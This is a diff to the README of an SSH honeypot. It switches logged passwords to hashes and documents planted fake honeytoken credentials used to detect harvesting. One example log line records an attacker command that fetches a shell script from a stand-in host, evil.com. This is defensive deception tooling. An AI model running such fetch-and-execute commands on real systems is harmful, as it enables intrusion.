@@ -45,7 +45,7 @@ One JSON object per line. Example events:
 
 ```json
 {"ts": "2026-04-28T09:00:00+00:00", "event": "connect", "src_ip": "1.2.3.4", "src_port": 54321, "session_id": "..."}
-{"ts": "...", "event": "auth_attempt", "src_ip": "1.2.3.4", "username": "root", "password": "123456", "accepted": true}
+{"ts": "...", "event": "auth_attempt", "src_ip": "1.2.3.4", "username": "root", "password_hash": "a1b2c3...", "accepted": true}
 {"ts": "...", "event": "command", "src_ip": "1.2.3.4", "session_id": "...", "username": "root", "cmd": "wget http://evil.com/shell.sh"}
 {"ts": "...", "event": "disconnect", "src_ip": "1.2.3.4", "session_id": "...", "duration_s": 47.2}
 ```
@@ -92,3 +92,24 @@ grep '"event": "connect"' honeypot.log | python3 -c "import sys,json; [print(jso
 - Use port 22 for maximum attacker attraction, or forward port 22 → 2222 with `iptables`/`nftables`.
 - Always accepts all passwords and public keys by design.
 - No real commands execute; no files leave the process.
+
+## Honeytokens
+
+The honeypot deliberately plants fake sensitive files to detect credential harvesting:
+
+| File | Contents |
+|------|----------|
+| `/opt/app/.env` | Fake `SECRET_KEY`, `AWS_SECRET_ACCESS_KEY`, `STRIPE_SECRET_KEY`, `GITHUB_TOKEN` |
+| `/root/.ssh/id_rsa` | Fake OpenSSH private key |
+| `/opt/app/config.py` | Fake `DATABASE_URL` with credentials, `SECRET_KEY` |
+
+If any of these values appear in external logs, threat intel feeds, or paste sites, they've been harvested.
+
+## Password Logging
+
+Passwords are logged in two ways:
+
+1. **Main log** (`honeypot.log`): SHA-256 hash of the password only (no plaintext)
+2. **Password log** (`honeypot-passwords.log`): Full JSON with `src_ip`, `username`, and `password` for threat intelligence
+
+This separation keeps the main log safe even if exposed, while preserving raw credentials for analysis.
